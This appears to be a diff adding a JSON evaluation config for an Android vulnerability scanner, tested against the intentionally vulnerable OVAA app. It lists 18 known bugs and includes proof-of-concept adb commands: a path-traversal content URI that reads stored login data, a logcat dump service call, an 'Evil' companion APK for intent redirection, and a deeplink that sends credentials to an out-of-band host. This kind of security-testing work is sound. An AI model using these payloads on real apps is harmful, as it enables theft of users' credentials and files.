@@ -1,0 +1,197 @@
+{
+  "_about": "Static-coverage + dynamic-PoC eval for android-oversecured-method against OVAA (oversecured/ovaa). Static tier asserts the rig/android engine enumerates every one of the 18 known source->sink bugs as a candidate (the direct 'every angle' measurement). Dynamic tier fires the adb-reachable PoCs (+ a companion subset) against OVAA booted on the AVD via prove-android.py. OVAA source: practice/ovaa/ovaa-src. NOTE: OVAA exercises only ~18 of the engine's 36 classes, so this eval alone is SELF-REFERENTIAL — a class OVAA lacks would never be tested here. The catalog is ALSO measured against the EXTERNAL corpus (Oversecured's published classes + the Android bug-bounty catalog) by rig/android/selftest-catalog.sh, which asserts every one of the 36 classes fires on a synthetic known-positive. Use BOTH: this (depth, real app, real PoCs) + selftest-catalog (breadth, external corpus).",
+  "package": "oversecured.ovaa",
+  "source": {
+    "manifest": "practice/ovaa/ovaa-src/app/src/main/AndroidManifest.xml",
+    "java": "practice/ovaa/ovaa-src/app/src/main/java",
+    "res": "practice/ovaa/ovaa-src/app/src/main/res",
+    "target_sdk": 28
+  },
+  "static_coverage": [
+    {
+      "bug": 1,
+      "name": "deeplink login_url cred exfil",
+      "expect_class": "C1_deeplink_param",
+      "expect_file": "DeeplinkActivity.java"
+    },
+    {
+      "bug": 2,
+      "name": "CredentialsProvider grant-chain dump",
+      "expect_class": "C10_wide_fileprovider",
+      "expect_file": "provider_paths.xml"
+    },
+    {
+      "bug": 3,
+      "name": "weak host validation /webview",
+      "expect_class": "C3_weak_host",
+      "expect_file": "DeeplinkActivity.java"
+    },
+    {
+      "bug": 4,
+      "name": "WebView local-file theft",
+      "expect_class": "C4_webview_file",
+      "expect_file": "WebViewActivity.java"
+    },
+    {
+      "bug": 5,
+      "name": "intent redirection redirect_intent",
+      "expect_class": "C5_intent_redirect",
+      "expect_file": "LoginActivity.java"
+    },
+    {
+      "bug": 6,
+      "name": "ACTION_PICK file theft",
+      "expect_class": "C6_implicit_pick",
+      "expect_file": "MainActivity.java"
+    },
+    {
+      "bug": 7,
+      "name": "insecure broadcast of creds",
+      "expect_class": "C7_insecure_bcast",
+      "expect_file": "MainActivity.java"
+    },
+    {
+      "bug": 8,
+      "name": "implicit WEBVIEW launch token leak",
+      "expect_class": "C6_implicit_pick",
+      "expect_file": "MainActivity.java"
+    },
+    {
+      "bug": 9,
+      "name": "DeleteFilesSerializable gadget",
+      "expect_class": null,
+      "expect_file": "DeleteFilesSerializable.java"
+    },
+    {
+      "bug": 10,
+      "name": "MemoryCorruptionParcelable gadget",
+      "expect_class": null,
+      "expect_file": "MemoryCorruptionParcelable.java"
+    },
+    {
+      "bug": 11,
+      "name": "MemoryCorruptionSerializable gadget",
+      "expect_class": null,
+      "expect_file": "MemoryCorruptionSerializable.java"
+    },
+    {
+      "bug": 12,
+      "name": "TheftOverwriteProvider traversal",
+      "expect_class": "C9_provider_traversal",
+      "expect_file": "TheftOverwriteProvider.java"
+    },
+    {
+      "bug": 13,
+      "name": "InsecureLoggerService log dump",
+      "expect_class": "C_file_io",
+      "expect_file": "InsecureLoggerService.java"
+    },
+    {
+      "bug": 14,
+      "name": "hardcoded AES key WeakCrypto",
+      "expect_class": "C12_crypto",
+      "expect_file": "WeakCrypto.java"
+    },
+    {
+      "bug": 15,
+      "name": "plugin createPackageContext",
+      "expect_class": "C11_dyn_load",
+      "expect_file": "OversecuredApplication.java"
+    },
+    {
+      "bug": 16,
+      "name": "over-broad FileProvider root path",
+      "expect_class": "C10_wide_fileprovider",
+      "expect_file": "provider_paths.xml"
+    },
+    {
+      "bug": 17,
+      "name": "hardcoded dev creds strings.xml",
+      "expect_class": "C13_leftover_creds",
+      "expect_file": "strings.xml"
+    },
+    {
+      "bug": 18,
+      "name": "DEX /sdcard/updater.apk man-in-disk",
+      "expect_class": "C11_dyn_load",
+      "expect_file": "OversecuredApplication.java"
+    }
+  ],
+  "dynamic_poc": [
+    {
+      "bug": 12,
+      "class": "C9_provider_traversal",
+      "mode": "adb",
+      "automatable": true,
+      "honesty": "Vuln real & triggered: provider returns a file outside its base dir. Setup only plants a known marker file to read; a real victim's own data sits there.",
+      "setup": [
+        "run-as oversecured.ovaa sh -c 'printf \"<?xml version=\\\"1.0\\\"?><map><string name=\\\"password\\\">S3cr3tMarker_RIG</string></map>\" > /data/data/oversecured.ovaa/shared_prefs/login_data.xml' || true"
+      ],
+      "prove": [
+        "--class",
+        "C9_provider_traversal",
+        "--poc",
+        "content read --uri 'content://oversecured.ovaa.theftoverwrite/..%2F..%2F..%2Fdata%2Fdata%2Foversecured.ovaa%2Fshared_prefs%2Flogin_data.xml'",
+        "--expect",
+        "S3cr3tMarker_RIG"
+      ]
+    },
+    {
+      "bug": 13,
+      "class": "C_file_io",
+      "mode": "adb",
+      "automatable": true,
+      "honesty": "Vuln real: exported service writes a logcat dump to an attacker-chosen path. API34 scopes content to OVAA's own logs (impact reduced, primitive intact).",
+      "setup": [],
+      "prove": [
+        "--class",
+        "C_file_io",
+        "--poc",
+        "am startservice -n oversecured.ovaa/.services.InsecureLoggerService -a oversecured.ovaa.action.DUMP --es oversecured.ovaa.extra.file /data/data/oversecured.ovaa/files/riglog_eval.txt",
+        "--pull",
+        "/data/data/oversecured.ovaa/files/riglog_eval.txt",
+        "--expect",
+        "oversecured.ovaa"
+      ]
+    },
+    {
+      "bug": 5,
+      "class": "C5_intent_redirect",
+      "mode": "companion",
+      "automatable": true,
+      "honesty": "Vuln real: unprivileged companion (separate uid) makes OVAA launch its OWN non-exported WebViewActivity (confused deputy). CAVEAT: redirect fires only when logged-in; eval sets that normal state via root-planted prefs. On a real target reach it via UI login, not root.",
+      "setup": [
+        "LOGIN_STATE"
+      ],
+      "prove": [
+        "--class",
+        "C5_intent_redirect",
+        "--companion-apk",
+        "/tmp/evil-c5/app/build/outputs/apk/debug/app-debug.apk",
+        "--launch",
+        "am start -n rig.companion/.Evil",
+        "--expect",
+        "WebViewActivity"
+      ]
+    },
+    {
+      "bug": 1,
+      "class": "C1_deeplink_param",
+      "mode": "adb",
+      "automatable": false,
+      "honesty": "NOT auto-proven: cred exfil needs an OOB listener + a victim login action (interactive). Marked interactive so the eval never fakes a pass.",
+      "poc": "am start -a android.intent.action.VIEW -d 'oversecured://ovaa/login?url=http://OOB' then a login"
+    }
+  ],
+  "pass_criteria": "Static GREEN when: every bug is anchored in its expect_file under expect_class (or any class for gadget payloads) AND no negative_control file appears as a high-confidence candidate. Precision = high-confidence candidates / total, reported for drift tracking.",
+  "_integrity": "Anti-overfit: each bug must be anchored in its TRUE source file (expect_file), not just by class label; negative_control files must yield NO high-confidence candidate; precision (high/total) is reported. A blanket engine that emits every class for every component FAILS the negative control and the per-file anchor, so 18/18 cannot be forced.",
+  "negative_control": [
+    "EntranceActivity.java",
+    "LoginData.java",
+    "LoginService.java",
+    "RetrofitInstance.java",
+    "LoginUtils.java",
+    "IntentUtils.java",
+    "UselessReceiver.java"
+  ]
+}
